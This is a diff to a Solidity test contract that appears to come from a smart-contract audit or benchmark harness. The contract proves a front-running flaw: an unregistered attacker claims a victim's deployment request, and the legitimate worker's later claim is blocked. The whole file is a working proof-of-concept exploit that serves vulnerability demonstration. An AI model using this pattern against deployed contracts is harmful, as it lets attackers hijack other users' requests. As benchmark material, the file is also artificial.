@@ -4,48 +4,54 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L02_r1 is ExhibitHarness {
-    address internal constant USER = address(0xB0B);
-    address internal constant LEGIT_WORKER = address(0xC0FFEE);
-    address internal constant ATTACKER = address(0xA77AC);
+    address constant LEGIT_WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    address constant VICTIM = address(0xCAFE);
+    address constant ATTACKER = address(0xB0B);
 
-    function _createRequest(address user, bytes32 pid) private returns (bytes32 rid) {
-        vm.prank(user);
-        rid = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "serverURL");
+    function _createDeploymentRequest(bytes32 pid, string memory prop) private returns (bytes32) {
+        vm.prank(VICTIM);
+        return blueprint.createProjectIDAndDeploymentRequest(pid, prop, "https://server.example");
+    }
+
+    function _claim(address who, bytes32 pid, bytes32 req) private returns (bool) {
+        vm.prank(who);
+        return _probe(
+            "legitWorkerClaims",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req)
+        );
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        // Baseline: legitimate worker can claim a fresh request.
-        bytes32 pid1 = keccak256("project-1");
-        bytes32 rid1 = _createRequest(USER, pid1);
-
+        // Legitimate worker registers a public key.
         vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe(
-            "legitWorkerClaim",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, rid1)
-        );
-        assertTrue(okBefore, "baseline legitimate claim failed");
-
-        // Attacker registers an arbitrary public key, then front-runs the legitimate worker.
-        vm.prank(ATTACKER);
         blueprint.setWorkerPublicKey(hex"1234");
 
+        // Baseline: legitimate worker can claim a fresh deployment request.
+        bytes32 pid1 = keccak256("project-1");
+        bytes32 req1 = _createDeploymentRequest(pid1, "proposal-1");
+        bool okBefore = _claim(LEGIT_WORKER, pid1, req1);
+        assertTrue(okBefore, "baseline claim failed");
+
+        // Victim creates another request; unregistered attacker claims it first.
         bytes32 pid2 = keccak256("project-2");
-        bytes32 rid2 = _createRequest(USER, pid2);
+        bytes32 req2 = _createDeploymentRequest(pid2, "proposal-2");
 
         vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pid2, rid2);
+        blueprint.submitDeploymentRequest(pid2, req2);
 
-        // Fresh legitimate claim on the attacker-claimed request must now revert.
-        vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe(
-            "legitWorkerClaim",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, rid2)
-        );
-        assertFalse(okAfter, "legitimate worker was not blocked");
+        // Attacker registers a worker key only after claiming.
+        vm.prank(ATTACKER);
+        blueprint.setWorkerPublicKey(hex"5678");
+
+        (, address assigned) = blueprint.requestDeploymentStatus(req2);
+        assertEq(assigned, ATTACKER, "attacker not assigned");
+
+        // Legitimate worker's fresh claim now reverts.
+        bool okAfter = _claim(LEGIT_WORKER, pid2, req2);
+        assertFalse(okAfter, "legit worker still able to claim");
     }
 }
